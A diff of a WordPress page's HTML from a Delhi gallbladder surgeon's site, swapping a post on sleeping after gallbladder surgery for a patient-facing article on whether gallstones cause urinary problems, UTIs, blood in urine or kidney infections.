var(--wp--preset--gradient--pale-ocean) !important;}.has-electric-grass-gradient-background{background: var(--wp--preset--gradient--electric-grass) !important;}.has-midnight-gradient-background{background: var(--wp--preset--gradient--midnight) !important;}.has-small-font-size{font-size: var(--wp--preset--font-size--small) !important;}.has-medium-font-size{font-size: var(--wp--preset--font-size--medium) !important;}.has-large-font-size{font-size: var(--wp--preset--font-size--large) !important;}.has-x-large-font-size{font-size: var(--wp--preset--font-size--x-large) !important;}
 :root :where(.wp-block-pullquote){font-size: 1.5em;line-height: 1.6;}
 </style>
-<link rel='stylesheet' id='ekit-widget-styles-css' href='/wp-content/plugins/elementskit-lite/widgets/init/assets/css/widget-styles.css?ver=3.9.7' media='all' />
-<link rel='stylesheet' id='ekit-responsive-css' href='/wp-content/plugins/elementskit-lite/widgets/init/assets/css/responsive.css?ver=3.9.7' media='all' />
+<link rel='stylesheet' id='kk-star-ratings-css' href='/wp-content/plugins/kk-star-ratings/src/core/public/css/kk-star-ratings.min.css?ver=5.4.10.2' media='all' />
+<link rel='stylesheet' id='ekit-widget-styles-css' href='/wp-content/plugins/elementskit-lite/widgets/init/assets/css/widget-styles.css?ver=3.9.2' media='all' />
+<link rel='stylesheet' id='ekit-responsive-css' href='/wp-content/plugins/elementskit-lite/widgets/init/assets/css/responsive.css?ver=3.9.2' media='all' />
 <script type='text/javascript'>
 		var elementskit = {
 			resturl: 'https://pawanindralal.com/wp-json/elementskit/v1/',
@@ -175,12 +180,22 @@ window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16
 
 		</script><script src="/wp-includes/js/jquery/jquery.min.js?ver=3.7.1" id="jquery-core-js"></script>
 <script src="/wp-includes/js/jquery/jquery-migrate.min.js?ver=3.4.1" id="jquery-migrate-js"></script>
-<link rel="https://api.w.org/" href="/wp-json/" /><link rel="alternate" title="JSON" type="application/json" href="/wp-json/wp/v2/posts/2457" /><link rel="EditURI" type="application/rsd+xml" title="RSD" href="/xmlrpc.php?rsd" />
+<link rel="https://api.w.org/" href="/wp-json/" /><link rel="alternate" title="JSON" type="application/json" href="/wp-json/wp/v2/posts/2517" /><link rel="EditURI" type="application/rsd+xml" title="RSD" href="/xmlrpc.php?rsd" />
 <meta name="generator" content="WordPress 6.8.5" />
-<link rel='shortlink' href='/?p=2457' />
-<link rel="alternate" title="oEmbed (JSON)" type="application/json+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fhow-to-sleep-after-gallbladder-surgery%2F" />
-<link rel="alternate" title="oEmbed (XML)" type="text/xml+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fhow-to-sleep-after-gallbladder-surgery%2F&#038;format=xml" />
-<style>
+<link rel='shortlink' href='/?p=2517' />
+<link rel="alternate" title="oEmbed (JSON)" type="application/json+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fdo-gallstones-cause-urinary-problems%2F" />
+<link rel="alternate" title="oEmbed (XML)" type="text/xml+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fdo-gallstones-cause-urinary-problems%2F&#038;format=xml" />
+<script type="application/ld+json">{
+    "@context": "https://schema.org/",
+    "@type": "CreativeWorkSeries",
+    "name": "Do Gallstones Cause Urinary Problems? {Doctor Guide}",
+    "aggregateRating": {
+        "@type": "AggregateRating",
+        "ratingValue": "4.7",
+        "bestRating": "5",
+        "ratingCount": "4"
+    }
+}</script><style>
         body {
             margin: 0;
             padding: 0;
@@ -332,9 +347,18 @@ window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16
             window.open('https://wa.me/+919891209609', '_blank');
         }
     </script>
+
+<div id="dpdp-cookie-banner" class="dpdp-cookie-banner" role="region" aria-label="Privacy and Cookie Notice" hidden>
+  <div class="dpdp-cookie-inner">
+    <p class="dpdp-cookie-text">We use essential cookies and process enquiry data solely to respond to your consultation requests in accordance with India&rsquo;s <strong>DPDP Act, 2023</strong>. Read our <a href="/privacy-policy/">Privacy Policy</a>.</p>
+    <div class="dpdp-cookie-actions">
+      <button type="button" id="dpdp-cookie-accept" class="dpdp-cookie-btn">Accept &amp; Continue</button>
+    </div>
+  </div>
+</div>
 </body>
 <link rel="pingback" href="/xmlrpc.php">
-<meta name="generator" content="Elementor 4.1.4; features: e_font_icon_svg, additional_custom_breakpoints; settings: css_print_method-internal, google_font-enabled, font_display-swap">
+<meta name="generator" content="Elementor 4.0.6; features: e_font_icon_svg, additional_custom_breakpoints; settings: css_print_method-internal, google_font-enabled, font_display-swap">
 			<style>
 				.e-con.e-parent:nth-of-type(n+4):not(.e-lazyloaded):not(.e-no-lazyload),
 				.e-con.e-parent:nth-of-type(n+4):not(.e-lazyloaded):not(.e-no-lazyload) * {
@@ -473,7 +497,7 @@ body {
 		</style>
 		</head>
 
-<body itemtype='https://schema.org/Blog' itemscope='itemscope' class="wp-singular post-template-default single single-post postid-2457 single-format-standard wp-custom-logo wp-embed-responsive wp-theme-astra ast-desktop ast-separate-container ast-two-container ast-no-sidebar astra-4.13.1 ast-blog-single-style-1 ast-single-post ast-inherit-site-logo-transparent ast-theme-transparent-header ast-hfb-header ast-normal-title-enabled elementor-default elementor-kit-307">
+<body itemtype='https://schema.org/Blog' itemscope='itemscope' class="wp-singular post-template-default single single-post postid-2517 single-format-standard wp-custom-logo wp-embed-responsive wp-theme-astra ast-desktop ast-separate-container ast-two-container ast-no-sidebar astra-4.13.1 ast-blog-single-style-1 ast-single-post ast-inherit-site-logo-transparent ast-theme-transparent-header ast-hfb-header ast-normal-title-enabled elementor-default elementor-kit-307">
 			<script>
 			(function(){var w=document.documentElement.clientWidth;if(w>0&&w<=921){document.body.classList.add('ast-header-break-point');document.body.classList.remove('ast-desktop');}})();
 			</script>
@@ -630,7 +654,7 @@ class="hfeed site" id="page">
 				
 
 <article
-class="post-2457 post type-post status-publish format-standard has-post-thumbnail hentry category-blog tag-best-sleep-position-after-gallbladder-surgery tag-best-way-to-sleep-after-gallbladder-surgery tag-can-i-lay-on-my-side-after-gallbladder-surgery tag-dr-pawanindra-lal tag-gallbladder-surgery-in-delhi tag-how-to-sleep-after-gallbladder-surgery tag-when-can-i-sleep-on-my-right-side-after-gallbladder-surgery ast-article-single" id="post-2457" itemtype="https://schema.org/CreativeWork" itemscope="itemscope">
+class="post-2517 post type-post status-publish format-standard has-post-thumbnail hentry category-blog tag-can-gallstones-cause-blood-in-urine tag-can-gallstones-cause-kidney-infection tag-can-gallstones-cause-uti tag-can-gallstones-cause-uti-symptoms tag-do-gallstones-cause-urinary-problems tag-dr-pawanindra-lal tag-gallbladder-surgeon-in-delhi tag-gallbladder-uti-symptoms ast-article-single" id="post-2517" itemtype="https://schema.org/CreativeWork" itemscope="itemscope">
 
 	
 	
@@ -641,8 +665,8 @@ class="post-2457 post type-post status-publish format-standard has-post-thumbnai
 		<header class="entry-header ">
 
 			
-			<div class="post-thumb-img-content post-thumb"><img fetchpriority="high" width="1024" height="576" src="/wp-content/uploads/2025/08/1qt9a5zyoc9220crkru916pwk8k3o2b8-1024x576.jpeg" class="attachment-large size-large wp-post-image" alt="How to Sleep After Gallbladder Surgery" itemprop="image" decoding="async" srcset="/wp-content/uploads/2025/08/1qt9a5zyoc9220crkru916pwk8k3o2b8-1024x576.jpeg 1024w, /wp-content/uploads/2025/08/1qt9a5zyoc9220crkru916pwk8k3o2b8-300x169.jpeg 300w, /wp-content/uploads/2025/08/1qt9a5zyoc9220crkru916pwk8k3o2b8-768x432.jpeg 768w, /wp-content/uploads/2025/08/1qt9a5zyoc9220crkru916pwk8k3o2b8-1536x864.jpeg 1536w, /wp-content/uploads/2025/08/1qt9a5zyoc9220crkru916pwk8k3o2b8.jpeg 1920w" sizes="(max-width: 1024px) 100vw, 1024px" /></div><h1 class="entry-title" itemprop="headline">How to Sleep After Gallbladder Surgery? {Easy Tips}</h1><div class="entry-meta">			<span class="comments-link">
-				<a href="/how-to-sleep-after-gallbladder-surgery/#respond">Leave a Comment</a>			</span>
+			<div class="post-thumb-img-content post-thumb"><img fetchpriority="high" width="1024" height="1024" src="/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png" class="attachment-large size-large wp-post-image" alt="do gallstones cause urinary problems" itemprop="image" decoding="async" srcset="/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png 1024w, /wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh-300x300.png 300w, /wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh-150x150.png 150w, /wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh-768x768.png 768w" sizes="(max-width: 1024px) 100vw, 1024px" /></div><h1 class="entry-title" itemprop="headline">Do Gallstones Cause Urinary Problems? {Doctor Guide}</h1><div class="entry-meta">			<span class="comments-link">
+				<a href="/do-gallstones-cause-urinary-problems/#respond">Leave a Comment</a>			</span>
 
 			 / <span class="ast-terms-link"><a href="/category/blog/" class="">Blog</a></span> / By <span class="posted-by vcard author" itemtype="https://schema.org/Person" itemscope="itemscope" itemprop="author">			<a title="View all posts by admin09"
 				href="/author/admin09/" rel="author"
@@ -664,7 +688,79 @@ class="post-2457 post type-post status-publish format-standard has-post-thumbnai
 
 		
 		
-<p>Gallbladder surgery, also known as cholecystectomy, is a common procedure done to remove the gallbladder when <strong><a href="/which-size-of-gallbladder-stone-is-dangerous/">gallstones</a></strong> or gallbladder-related problems cause severe pain or complications. While the surgery itself usually has a smooth recovery process, many patients struggle with one particular challenge — sleeping comfortably after gallbladder surgery. Sleep is critical for healing, yet discomfort, incisions, and body positioning can make it difficult to rest properly.</p>
+
+<div class="kk-star-ratings kksr-auto kksr-align-left kksr-valign-top"
+    data-payload='{&quot;align&quot;:&quot;left&quot;,&quot;id&quot;:&quot;2517&quot;,&quot;slug&quot;:&quot;default&quot;,&quot;valign&quot;:&quot;top&quot;,&quot;ignore&quot;:&quot;&quot;,&quot;reference&quot;:&quot;auto&quot;,&quot;class&quot;:&quot;&quot;,&quot;count&quot;:&quot;4&quot;,&quot;legendonly&quot;:&quot;&quot;,&quot;readonly&quot;:&quot;&quot;,&quot;score&quot;:&quot;4.7&quot;,&quot;starsonly&quot;:&quot;&quot;,&quot;best&quot;:&quot;5&quot;,&quot;gap&quot;:&quot;5&quot;,&quot;greet&quot;:&quot;Rate this post&quot;,&quot;legend&quot;:&quot;4.7\/5 - (4 votes)&quot;,&quot;size&quot;:&quot;24&quot;,&quot;title&quot;:&quot;Do Gallstones Cause Urinary Problems? {Doctor Guide}&quot;,&quot;width&quot;:&quot;133.8&quot;,&quot;_legend&quot;:&quot;{score}\/{best} - ({count} {votes})&quot;,&quot;font_factor&quot;:&quot;1.25&quot;}'>
+            
+<div class="kksr-stars">
+    
+<div class="kksr-stars-inactive">
+            <div class="kksr-star" data-star="1" style="padding-right: 5px">
+            
+
+<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
+        </div>
+            <div class="kksr-star" data-star="2" style="padding-right: 5px">
+            
+
+<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
+        </div>
+            <div class="kksr-star" data-star="3" style="padding-right: 5px">
+            
+
+<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
+        </div>
+            <div class="kksr-star" data-star="4" style="padding-right: 5px">
+            
+
+<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
+        </div>
+            <div class="kksr-star" data-star="5" style="padding-right: 5px">
+            
+
+<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
+        </div>
+    </div>
+    
+<div class="kksr-stars-active" style="width: 133.8px;">
+            <div class="kksr-star" style="padding-right: 5px">
+            
+
+<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
+        </div>
+            <div class="kksr-star" style="padding-right: 5px">
+            
+
+<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
+        </div>
+            <div class="kksr-star" style="padding-right: 5px">
+            
+
+<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
+        </div>
+            <div class="kksr-star" style="padding-right: 5px">
+            
+
+<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
+        </div>
+            <div class="kksr-star" style="padding-right: 5px">
+            
+
+<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
+        </div>
+    </div>
+</div>
+                
+
+<div class="kksr-legend" style="font-size: 19.2px;">
+            4.7/5 - (4 votes)    </div>
+    </div>
+
+<p>Gallstones are small, hardened deposits that form inside the gallbladder. They are mostly made up of cholesterol, bile salts, and other digestive fluids. While gallstones are commonly associated with abdominal pain, nausea, or digestive discomfort, many people wonder if they can also affect the urinary system. Questions like <em>“<strong><a href="/do-gallstones-cause-urinary-problems/">do gallstones cause urinary problems</a></strong>”</em> or <em>“can gallstones cause UTI”</em> are often raised by patients because the symptoms of gallstones can sometimes mimic urinary issues.</p>
+
+
+
+<p>In this blog, we will explore how gallstones may overlap with urinary symptoms, whether they can trigger infections like UTIs, and what patients need to know about diagnosis and treatment. For advanced care, consulting an expert like <strong><a href="/">Dr. Pawanindra Lal</a></strong>, an experienced <strong><a href="/services/gallbladder-surgeon-in-delhi/">Gallbladder Surgeon in Delhi</a></strong>, can help in understanding and managing these conditions effectively.</p>
 
 
 
@@ -732,209 +828,223 @@ class="post-2457 post type-post status-publish format-standard has-post-thumbnai
 
 
 
-<p>This guide will help you understand the <strong><a href="/how-to-sleep-after-gallbladder-surgery/">best ways to sleep after gallbladder surgery</a></strong>, practical tips for comfort, and when you can resume your normal sleeping positions. It will also address common concerns such as <em>“Can I lay on my side after gallbladder surgery?”</em> or <em>“When can I sleep on my right side after gallbladder surgery?”</em> so you feel confident during recovery.</p>
+<h3 class="wp-block-heading">Understanding Gallstones</h3>
 
 
 
-<h3 class="wp-block-heading">What is Gallbladder?</h3>
+<p>Gallstones are hardened deposits that form inside the gallbladder, a small pear-shaped organ located beneath the liver. The gallbladder’s role is to store and release bile, which helps in digesting fats. When the balance of substances like cholesterol, bile salts, and bilirubin in bile is disturbed, stones may form.</p>
 
 
 
-<figure class="wp-block-image size-full"><img decoding="async" width="1024" height="1024" src="/wp-content/uploads/2025/08/Gemini_Generated_Image_j7zvroj7zvroj7zv-1.png" alt="Gallbladder" class="wp-image-2475" srcset="/wp-content/uploads/2025/08/Gemini_Generated_Image_j7zvroj7zvroj7zv-1.png 1024w, /wp-content/uploads/2025/08/Gemini_Generated_Image_j7zvroj7zvroj7zv-1-300x300.png 300w, /wp-content/uploads/2025/08/Gemini_Generated_Image_j7zvroj7zvroj7zv-1-150x150.png 150w, /wp-content/uploads/2025/08/Gemini_Generated_Image_j7zvroj7zvroj7zv-1-768x768.png 768w" sizes="(max-width: 1024px) 100vw, 1024px" /></figure>
+<p>These stones can vary in size — from as small as a grain of sand to as large as a golf ball. Some people may have just one stone, while others can develop multiple stones. Many gallstones remain “silent,” meaning they do not cause noticeable symptoms and are often discovered by chance during imaging tests for other health issues.</p>
 
 
 
-<p>The<strong> <a href="https://en.wikipedia.org/wiki/Gallbladder" target="_blank" rel="noopener">gallbladder</a></strong> is a small, pear-shaped organ located just beneath your liver on the right side of your abdomen. Its main function is to store and release bile, a digestive fluid produced by the liver. Bile helps break down fats in the small intestine, making digestion smoother and more efficient.</p>
+<h3 class="wp-block-heading">Symptoms of Gallstones</h3>
 
 
 
-<p>Some common symptoms of gallbladder problems include:</p>
+<p>While gallstones can be symptomless, they often make themselves known when they obstruct the flow of bile. This blockage creates intense discomfort, known as a gallbladder attack or biliary colic.</p>
 
 
 
-<ul class="wp-block-list">
-<li>Sharp pain in the upper right abdomen (especially after fatty meals)</li>
-
-
-
-<li>Indigestion, nausea, or bloating</li>
-
-
-
-<li>Vomiting after eating heavy food</li>
-
-
-
-<li>Fever or jaundice (in severe cases of infection or blockage)</li>
-</ul>
-
-
-
-<p>Since the gallbladder isn’t vital, its removal usually does not interfere with digestion long-term. Your body simply adjusts to releasing bile directly into the intestine instead of storing it.</p>
-
-
-
-<h3 class="wp-block-heading">Understanding Gallbladder Surgery</h3>
-
-
-
-<p>Gallbladder surgery, medically called a cholecystectomy, is the procedure used to remove the <strong><a href="/can-gallbladder-issues-cause-weight-gain/">gallbladder issues</a></strong>. It is one of the most commonly performed surgeries worldwide and is considered safe and effective. The main reason for surgery is the presence of gallstones (hardened deposits of bile that cause pain and blockages), but it may also be needed for other gallbladder-related conditions.</p>
-
-
-
-<h4 class="wp-block-heading">Types of Gallbladder Surgery</h4>
-
-
-
-<p>There are two main techniques used by surgeons:</p>
-
-
-
-<ol class="wp-block-list">
-<li><strong>Laparoscopic Cholecystectomy (Keyhole Surgery)</strong>: This is the most common method where surgeons make small cuts in the abdomen and use a laparoscope to remove the gallbladder. It is minimally invasive, causes less pain, leaves smaller scars, and allows patients to recover quickly, usually within a day or two.<br></li>
-
-
-
-<li><strong>Open Cholecystectomy:</strong> In this method, a larger incision is made in the upper abdomen to directly remove the gallbladder. It is usually recommended in cases of severe infection, complications, or large gallstones. Recovery takes longer, often requiring a hospital stay of several days.</li>
-</ol>
-
-
-
-<h3 class="wp-block-heading">Why Sleep Is Important After Gallbladder Surgery</h3>
-
-
-
-<p>Sleep is one of the most vital components of post-surgical recovery. During deep sleep, your body releases hormones that promote tissue repair, reduce inflammation, and strengthen immunity. For patients who recently had gallbladder removal, lack of good sleep can result in:</p>
+<h4 class="wp-block-heading"><strong>Common symptoms include:</strong></h4>
 
 
 
 <ul class="wp-block-list">
-<li><strong>Slower healing of incisions</strong> – because tissue regeneration is reduced without quality rest.</li>
+<li>Sudden, sharp pain in the upper right or middle abdomen.</li>
 
 
 
-<li><strong>Increased pain sensitivity</strong> – fatigue makes you more aware of discomfort.</li>
+<li>Pain radiating to the right shoulder or back.</li>
 
 
 
-<li><strong>Weaker immunity</strong> – making you more prone to infections.</li>
+<li>Nausea and vomiting after meals.</li>
 
 
 
-<li><strong>Emotional distress</strong> – poor sleep can increase anxiety and frustration during recovery.</li>
+<li>Indigestion, bloating, or gas, especially after fatty foods.</li>
+
+
+
+<li>Fever, chills, and jaundice in cases of gallbladder infection.</li>
 </ul>
 
 
 
-<p>The problem, however, is that after gallbladder surgery you may feel:</p>
+<h3 class="wp-block-heading">Do Gallstones Really Cause Urinary Problems?</h3>
+
+
+
+<p>When patients complain of urinary problems like frequent urination, burning sensation, or blood in urine, <strong><a href="/which-size-of-gallbladder-stone-is-dangerous/">gallstones</a></strong> are not usually the first cause doctors suspect. This is because gallstones are located in the gallbladder, which is part of the digestive system, not the urinary tract.</p>
+
+
+
+<p>However, there are some reasons why patients may think gallstones and urinary issues are related:</p>
 
 
 
 <ul class="wp-block-list">
-<li>Pain in the upper abdomen or at incision sites.</li>
+<li><strong>Referred Pain</strong>: Gallstone pain often radiates to the lower abdomen and back, making it feel like bladder or kidney pain.</li>
 
 
 
-<li>A pulling sensation when changing positions.</li>
+<li><strong>Abdominal Pressure</strong>: A swollen or inflamed gallbladder can create a sense of heaviness, which may mimic urinary discomfort.</li>
 
 
 
-<li>Discomfort when lying flat on the stomach or side.</li>
+<li><strong>General Symptoms</strong>: Fatigue, fever, or nausea caused by gallstones may overlap with those seen in urinary tract infections.</li>
 </ul>
 
 
 
-<p>Therefore, adopting the <strong><a href="/how-to-sleep-after-gallbladder-surgery/">best sleep position after gallbladder surgery</a></strong> and using supportive techniques is essential for uninterrupted rest.</p>
+<p>So, to answer the question <em>“<strong><a href="/do-gallstones-cause-urinary-problems/">do gallstones cause urinary problems</a></strong>?”</em>: gallstones do not directly cause urinary problems, but their symptoms can be easily confused with those of urinary conditions.</p>
 
 
 
-<h3 class="wp-block-heading">Best Sleeping Positions After Gallbladder Surgery</h3>
+<h3 class="wp-block-heading">Gallstones and UTI: What’s the Connection?</h3>
 
 
 
-<figure class="wp-block-image size-large"><img loading="lazy" decoding="async" width="1024" height="1024" src="/wp-content/uploads/2025/08/Gemini_Generated_Image_yy2o6syy2o6syy2o-1024x1024.png" alt="Sleeping Position After Gallbladder Surgery" class="wp-image-2470" srcset="/wp-content/uploads/2025/08/Gemini_Generated_Image_yy2o6syy2o6syy2o-1024x1024.png 1024w, /wp-content/uploads/2025/08/Gemini_Generated_Image_yy2o6syy2o6syy2o-300x300.png 300w, /wp-content/uploads/2025/08/Gemini_Generated_Image_yy2o6syy2o6syy2o-150x150.png 150w, /wp-content/uploads/2025/08/Gemini_Generated_Image_yy2o6syy2o6syy2o-768x768.png 768w, /wp-content/uploads/2025/08/Gemini_Generated_Image_yy2o6syy2o6syy2o-1536x1536.png 1536w, /wp-content/uploads/2025/08/Gemini_Generated_Image_yy2o6syy2o6syy2o.png 2048w" sizes="(max-width: 1024px) 100vw, 1024px" /></figure>
+<figure class="wp-block-image size-full"><img decoding="async" width="1024" height="1024" src="/wp-content/uploads/2025/09/Gemini_Generated_Image_e3yegze3yegze3ye-1.png" alt="Gallstones and UTI" class="wp-image-2530" srcset="/wp-content/uploads/2025/09/Gemini_Generated_Image_e3yegze3yegze3ye-1.png 1024w, /wp-content/uploads/2025/09/Gemini_Generated_Image_e3yegze3yegze3ye-1-300x300.png 300w, /wp-content/uploads/2025/09/Gemini_Generated_Image_e3yegze3yegze3ye-1-150x150.png 150w, /wp-content/uploads/2025/09/Gemini_Generated_Image_e3yegze3yegze3ye-1-768x768.png 768w" sizes="(max-width: 1024px) 100vw, 1024px" /></figure>
 
 
 
-<p>After gallbladder surgery, finding the right position to sleep is crucial for comfort and faster recovery. Since the abdomen is healing, the wrong position can put unnecessary strain on the stitches or cause pain. That’s why doctors usually recommend certain postures that provide maximum support and reduce the risk of discomfort.</p>
-
-
-
-<p>Some of the best sleeping positions after gallbladder surgery include:</p>
+<p>The <strong><a href="https://en.wikipedia.org/wiki/Urinary_tract_infection" target="_blank" rel="noopener">urinary tract</a></strong> and gallbladder are separate systems, but complications from gallstones can sometimes increase the risk of infections. For example:</p>
 
 
 
 <ul class="wp-block-list">
-<li><strong>On your back (flat or slightly elevated):</strong> Keeps the abdomen relaxed and avoids pressure on the incision.</li>
+<li><strong>Severe gallbladder infection (cholecystitis)</strong> may weaken the body’s immune system, making urinary tract infections (UTIs) more likely.</li>
 
 
 
-<li><strong>Semi-reclined position:</strong> Sleeping in a recliner or with extra pillows behind your back can reduce bloating and help breathing.</li>
+<li><strong>Gallstone-related pain</strong> in the lower abdomen may be misinterpreted as UTI pain, leading to confusion.</li>
 
 
 
-<li><strong>On your left side with support:</strong> If you feel stable, lying on your left side with a pillow between your knees can ease pressure.</li>
+<li>Rarely, gallstones causing systemic infection can spread bacteria into the bloodstream, indirectly affecting the urinary tract.</li>
 </ul>
 
 
 
-<p>Avoid lying on your stomach or twisting too much during sleep, as it can pull on the incision and slow down healing.</p>
-
-
-
-<h3 class="wp-block-heading">Sleeping on Your Back – The Safest Position</h3>
-
-
-
-<p>Sleeping on your back is considered the safest and most comfortable position during the initial days of recovery. This position evenly distributes your body weight and minimizes pressure on the abdomen, helping the surgical wounds heal without stress.</p>
-
-
-
-<h4 class="wp-block-heading">Benefits of Sleeping on Your Back:</h4>
+<p>Some patients ask, <em>“can gallstones cause UTI?”</em> or <em>“can gallstones cause UTI symptoms?”</em>. The answer is that gallstones themselves don’t infect the urinary tract, but the complications they create may indirectly make UTIs more likely or cause overlapping symptoms such as:</p>
 
 
 
 <ul class="wp-block-list">
-<li><strong>Less strain on the stitches</strong> – protects incision areas from unnecessary pulling.</li>
+<li>Burning during urination.</li>
 
 
 
-<li><strong>Better breathing</strong> – keeps the chest and abdomen relaxed.</li>
+<li>Urinary urgency or frequency.</li>
 
 
 
-<li><strong>Reduced acid reflux</strong> – when slightly elevated, it prevents digestive discomfort.</li>
-
-
-
-<li><strong>Lower risk of rolling over</strong> – keeps your body stable during sleep.</li>
+<li>Discomfort in the lower abdomen.</li>
 </ul>
 
 
 
-<p>Many patients also find it helpful to use:</p>
+<h3 class="wp-block-heading">Can Gallstones Cause Blood in Urine?</h3>
+
+
+
+<p>One of the most common concerns patients raise is <em>“<strong><a href="/do-gallstones-cause-urinary-problems/">can gallstones cause blood in urine</a></strong>?”</em>. Medically, gallstones are not directly linked to blood in urine because they affect the gallbladder and bile ducts, not the urinary system. However, certain situations can create confusion:</p>
 
 
 
 <ul class="wp-block-list">
-<li><strong>A wedge pillow or multiple pillows</strong> to slightly elevate the upper body.</li>
+<li><strong>Referred Pain</strong> → Gallbladder pain radiates to the abdomen and back, sometimes making patients think it is coming from the urinary tract.</li>
 
 
 
-<li><strong>A recliner chair</strong> for the first few nights, as it prevents accidental side rolling.</li>
+<li><strong>Co-existing Conditions</strong> → A person may have both gallstones and urinary tract issues such as kidney stones or infections, which can cause blood in urine.</li>
+
+
+
+<li><strong>Infection Spread</strong> → In rare cases, severe gallbladder infections may weaken the body’s defenses, making the urinary tract prone to infection, which may then cause hematuria (blood in urine).</li>
 </ul>
 
 
 
-<h3 class="wp-block-heading">Sleeping on Your Side – Is It Safe?</h3>
+<p>So, gallstones alone do not cause blood in urine, but complications from gallstones or parallel urinary conditions may explain the overlap.</p>
 
 
 
-<p>Many patients wonder whether it is safe to sleep on their side after gallbladder surgery. While it is not completely unsafe, it depends on which side you choose and how far along you are in recovery. Sleeping on your side too soon can put pressure on the abdominal area and cause discomfort, especially if the incisions are fresh.</p>
+<h3 class="wp-block-heading">Gallstones and Kidney Infections: Is There a Link?</h3>
 
 
 
-<p>Generally, doctors recommend waiting a few days before trying side sleeping. Once pain decreases, you can carefully try sleeping on your left side with the support of pillows.</p>
+<figure class="wp-block-image size-full"><img loading="lazy" decoding="async" width="1024" height="1024" src="/wp-content/uploads/2025/09/Gemini_Generated_Image_meeu4imeeu4imeeu.png" alt="Gallstones and Kidney Infections" class="wp-image-2532" srcset="/wp-content/uploads/2025/09/Gemini_Generated_Image_meeu4imeeu4imeeu.png 1024w, /wp-content/uploads/2025/09/Gemini_Generated_Image_meeu4imeeu4imeeu-300x300.png 300w, /wp-content/uploads/2025/09/Gemini_Generated_Image_meeu4imeeu4imeeu-150x150.png 150w, /wp-content/uploads/2025/09/Gemini_Generated_Image_meeu4imeeu4imeeu-768x768.png 768w" sizes="(max-width: 1024px) 100vw, 1024px" /></figure>
+
+
+
+<p>Another common query is <em>“can gallstones cause kidney infection?”</em>. While gallstones do not directly infect the kidneys, they may contribute indirectly:</p>
+
+
+
+<ul class="wp-block-list">
+<li><strong>Systemic Infection</strong> → Severe gallbladder infections can spread bacteria in the bloodstream, increasing the risk of kidney infection in vulnerable patients.</li>
+
+
+
+<li><strong>Immune Weakness</strong> → Frequent gallbladder attacks and ongoing inflammation may weaken the immune system, making the body more susceptible to urinary tract or kidney infections.</li>
+
+
+
+<li><strong>Misdiagnosis</strong> → Gallstone pain in the abdomen may sometimes feel like kidney infection pain, especially if the discomfort radiates to the back.</li>
+</ul>
+
+
+
+<h4 class="wp-block-heading"><strong>Key Difference</strong>:</h4>
+
+
+
+<ul class="wp-block-list">
+<li><strong>Gallstones</strong> → Cause digestive issues (bloating, fatty food intolerance, abdominal pain).</li>
+
+
+
+<li><strong>Kidney infections</strong> → Cause urinary issues (burning, blood in urine, fever, painful urination).</li>
+</ul>
+
+
+
+<p>Even though gallstones don’t directly cause kidney infections, the confusion of overlapping symptoms makes medical evaluation necessary.</p>
+
+
+
+<h3 class="wp-block-heading">Treatment Options for Gallstones and Urinary Problems</h3>
+
+
+
+<p>Managing gallstones depends on their size, symptoms, and complications. If gallstones are silent, no treatment may be required. But when they cause repeated pain or confusion with urinary problems, active treatment is needed.</p>
+
+
+
+<p><strong>Treatment approaches for gallstones include:</strong></p>
+
+
+
+<ul class="wp-block-list">
+<li><strong>Lifestyle and diet changes</strong> → Avoid fatty and fried foods, eat smaller meals.</li>
+
+
+
+<li><strong>Medications</strong> → Rarely used, may dissolve small cholesterol stones but not always effective.</li>
+
+
+
+<li><strong>Surgery (<a href="/services/gallbladder-surgeon-in-delhi/">Cholecystectomy</a>)</strong> → The most common and permanent solution. Performed either laparoscopically (minimally invasive) or through open surgery.</li>
+</ul>
+
+
+
+<p>If urinary problems are present alongside gallstones, doctors also check for UTIs, kidney stones, or bladder infections. Antibiotics, pain relief medicines, or urological procedures may be recommended depending on the case.</p>
 
 
 
@@ -1002,292 +1112,19 @@ class="post-2457 post type-post status-publish format-standard has-post-thumbnai
 
 
 
-<h4 class="wp-block-heading">Tips for Side Sleeping After Gallbladder Surgery:</h4>
+<h3 class="wp-block-heading">Final Thoughts</h3>
 
 
 
-<ul class="wp-block-list">
-<li><strong>Choose the left side</strong> – reduces pressure on the liver and surgical site.</li>
+<p>So, <em>do gallstones cause urinary problems?</em> — Not directly. Gallstones primarily affect the digestive system, but their pain patterns and complications can overlap with urinary issues. This overlap often confuses patients, leading them to believe gallstones are behind UTI-like symptoms, blood in urine, or kidney infections.</p>
 
 
 
-<li><strong>Use a pillow between your knees</strong> – keeps the spine aligned and reduces strain.</li>
+<p>While gallstones themselves don’t cause urinary tract infections or kidney disease, they can indirectly contribute by weakening the immune system, spreading infection, or simply mimicking urinary symptoms. the right approach is accurate diagnosis and timely treatment.</p>
 
 
 
-<li><strong>Place a soft cushion near the abdomen</strong> – offers gentle support and prevents rolling.</li>
-
-
-
-<li><strong>Avoid lying directly on the right side initially</strong> – since the gallbladder is located there, it can be more sensitive.</li>
-</ul>
-
-
-
-<h3 class="wp-block-heading">When Can I Sleep on My Right Side After Gallbladder Surgery?</h3>
-
-
-
